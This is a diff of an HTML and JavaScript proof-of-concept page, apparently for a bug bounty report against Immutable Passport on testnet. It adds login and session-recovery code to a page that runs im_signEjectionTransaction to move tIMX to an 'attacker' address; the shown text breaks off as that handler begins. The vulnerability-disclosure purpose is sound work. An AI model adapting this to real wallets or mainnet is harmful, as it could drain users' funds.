@@ -8,39 +8,115 @@ button{background:#2563eb;border:0;font-weight:700}button:disabled{background:#4
 pre{white-space:pre-wrap;word-break:break-all;background:#000;padding:12px;border-radius:10px;min-height:120px}</style></head>
 <body><h2>PoC Immutable — TESTNET SAJA</h2>
 <p>Login email <b>dnmlywn@bugcrowdninja.com</b>. Tanpa Hub, tanpa key.</p>
-<div class="warn">Kalau muncul kotak <b>“Pop-up blocked”</b>: tap <b>Try again</b>, <b>JANGAN tap X</b>.<br>
-Login kebuka di tab baru — selesaikan di sana, jangan ditutup sebelum beres. Nggak perlu ubah pengaturan Chrome.</div>
+<div class="warn">Sudah login di tab sebelah (Logged In) tapi halaman ini stuck?
+Tap tombol <b>1b. Cek sesi / lanjut</b> — sesi dipulihkan tanpa popup baru.<br>
+Kalau muncul kotak <b>“Pop-up blocked”</b>: tap <b>Try again</b>, <b>JANGAN tap X</b>.</div>
 <input id="attacker" placeholder="Alamat tujuan test kedua (0x...)">
 <button id="login" disabled>Menyiapkan…</button>
+<button id="resume" disabled>1b. Sudah login di tab sebelah? Cek sesi / lanjut</button>
 <button id="poc" disabled>2. Jalankan im_signEjectionTransaction (0.001 tIMX)</button>
 <button id="broadcast" disabled>3. Broadcast hasil signed</button>
 <pre id="log">siap</pre>
 <script type="module">
 import { connectWallet, IMMUTABLE_ZKEVM_TESTNET_CHAIN } from 'https://cdn.jsdelivr.net/npm/@imtbl/wallet@2.26.0/+esm';
+import { Auth } from 'https://cdn.jsdelivr.net/npm/@imtbl/auth@2.26.0/+esm';
 const $=id=>document.getElementById(id), log=m=>{$('log').textContent+='\n'+m};
 let provider,account,signed,busy=false;
+// Auth sendiri, config sama persis internal connectWallet sandbox,
+// supaya sesi bisa dicek/dipulihkan tanpa bergantung postMessage popup.
+const auth=new Auth({
+ clientId:'mjtCL8mt06BtbxSkp2vbrYStKWnXVZfo',
+ redirectUri:'https://auth.immutable.com/im-logged-in',
+ popupRedirectUri:'https://auth.immutable.com/im-logged-in',
+ logoutRedirectUri:'https://auth.immutable.com/im-logged-in',
+ scope:'openid profile email offline_access transact',
+ audience:'platform_api',
+ authenticationDomain:'https://auth.immutable.com',
+ passportDomain:'https://passport.sandbox.immutable.com',
+});
+// Popup/tab auth yang berhasil kirim {code,state} via postMessage;
+// tangkap juga di sini (connectWallet internal hanya pasang listener ini
+// kalau getUser tidak disediakan).
+window.addEventListener('message',async e=>{
+ if(e.origin!=='https://auth.immutable.com'||!e.data?.code||!e.data?.state)return;
+ log('code login diterima dari tab auth, menukar token...');
+ const d=new URLSearchParams(location.search);
+ d.set('code',e.data.code); d.set('state',e.data.state);
+ history.replaceState(null,'','?'+d.toString());
+ try{await auth.loginCallback(); log('token tersimpan, cek sesi...'); await checkSession();}
+ catch(err){log('ERROR tukar token: '+(err.message||err))}
+ d.delete('code'); d.delete('state');
+ history.replaceState(null,'',d.toString()?'?'+d.toString():location.pathname);
+});
+const timeout=(p,ms,label)=>Promise.race([p,new Promise((_,rej)=>setTimeout(()=>rej(new Error(label+' timeout '+ms/1000+' dtk')),ms))]);
+// Pulihkan sesi dari cookie auth.immutable.com lewat silent iframe
+// (signinSilent prompt=none) — tanpa popup, tanpa postMessage opener.
+let silentPromise=null,silentTriedAt=0;
+async function silentRecover(force=false){
+ const cached=await auth.getUser().catch(()=>null);
+ if(cached&&!force)return cached;
+ if(silentPromise)return silentPromise;
+ if(!force&&Date.now()-silentTriedAt<20000)return cached;
+ silentTriedAt=Date.now();
+ silentPromise=timeout(auth.forceUserRefresh(),20000,'silent login')
+  .catch(e=>{log('silent login gagal: '+(e.message||e));return null})
+  .finally(()=>{silentPromise=null});
+ return silentPromise;
+}
+async function getUser(force,opts){
+ const cached=await auth.getUser().catch(()=>null);
+ if(cached&&!force)return cached;
+ if(force||opts?.silent){const s=await silentRecover(!!force);return s||cached}
+ const s=await silentRecover();
+ if(s)return s;
+ log('sesi belum ada, buka login popup...');
+ return auth.getUserOrLogin();
+}
 $('attacker').value=localStorage.getItem('poc-attacker')||'';
 $('attacker').oninput=e=>localStorage.setItem('poc-attacker',e.target.value.trim());
 const rpc=async(method,params)=>{const r=await fetch('https://rpc.testnet.immutable.com',{method:'POST',headers:{'content-type':'application/json'},body:JSON.stringify({jsonrpc:'2.0',id:1,method,params})});return (await r.json()).result};
 const bal=async a=>Number(BigInt(await rpc('eth_getBalance',[a,'latest'])))/1e18;
-// Pre-init provider saat halaman dibuka, biar tap tombol 1 langsung buka popup
-// (popup yang dibuka sesudah await panjang diblokir Chrome mobile).
+async function showAccount(a){
+ account=a; log('SCW: '+a); log('saldo tIMX: '+await bal(a));
+ log('saldo 0? faucet testnet Immutable, lalu tap 1b lagi');
+ $('poc').disabled=false; $('login').textContent='1. Login Passport testnet (sudah login)';
+}
+async function checkSession(){
+ if(!provider)return null;
+ const accs=await timeout(provider.request({method:'eth_accounts'}),25000,'cek sesi').catch(e=>{log('ERROR cek sesi: '+(e.message||e));return[]});
+ if(accs?.[0]){await showAccount(accs[0]);return accs[0]}
+ log('sesi belum ketemu di halaman ini');
+ return null;
+}
 try{
- provider=await connectWallet({chains:[IMMUTABLE_ZKEVM_TESTNET_CHAIN]});
+ provider=await connectWallet({chains:[IMMUTABLE_ZKEVM_TESTNET_CHAIN],getUser});
  $('login').disabled=false; $('login').textContent='1. Login Passport testnet';
- log('provider siap, tap tombol 1 sekali saja');
+ $('resume').disabled=false;
+ log('provider siap. Sudah login di tab sebelah? tap 1b. Belum? tap 1.');
+ checkSession();
 }catch(e){log('ERROR siap: '+(e.message||e))}
+// Balik ke tab ini sesudah login di tab sebelah: cek sesi otomatis.
+document.addEventListener('visibilitychange',()=>{
+ if(document.visibilityState==='visible'&&provider&&!account){log('balik ke tab PoC, cek sesi...');checkSession()}
+});
+$('resume').onclick=async()=>{
+ log('cek sesi / lanjut (tanpa popup dulu)...');
+ if(await checkSession())return;
+ try{
+  const accs=await timeout(provider.request({method:'eth_requestAccounts'}),60000,'lanjut login');
+  if(accs?.[0])await showAccount(accs[0]);
+ }catch(e){log('ERROR lanjut: '+(e.message||e));log('>> kalau tab auth bilang Logged In, balik sini tap 1b lagi')}
+};
 $('login').onclick=async()=>{if(busy||!provider)return; busy=true; $('login').disabled=true;
  try{log('login... kalau muncul Pop-up blocked, tap Try again, jangan X');
- [account]=await provider.request({method:'eth_requestAccounts'});
- log('SCW: '+account); log('saldo tIMX: '+await bal(account));
- log('saldo 0? faucet: hub.immutable.com / play.immutable.com testnet, lalu refresh');
- $('poc').disabled=false;
+ log('login di tab baru, sesudah Logged In balik tab ini / tap 1b');
+ const accs=await timeout(provider.request({method:'eth_requestAccounts'}),180000,'login');
+ if(accs?.[0])await showAccount(accs[0]);
 }catch(e){const m=e.message||String(e);
  log('ERROR login: '+m);
  if(/Popup closed/i.test(m))log('>> itu karena kotak popup ditutup (X). Tap tombol 1 lagi, lalu Try again.');
- $('login').disabled=false;
-}finally{busy=false}};
+ if(/timeout/i.test(m))log('>> popup nggak balik. Kalau tab auth Logged In, tap 1b.');
+}finally{busy=false;$('login').disabled=false}};
 $('poc').onclick=async()=>{try{
  const atk=$('attacker').value.trim();
  log('saldo tujuan sebelum: '+await bal(atk));
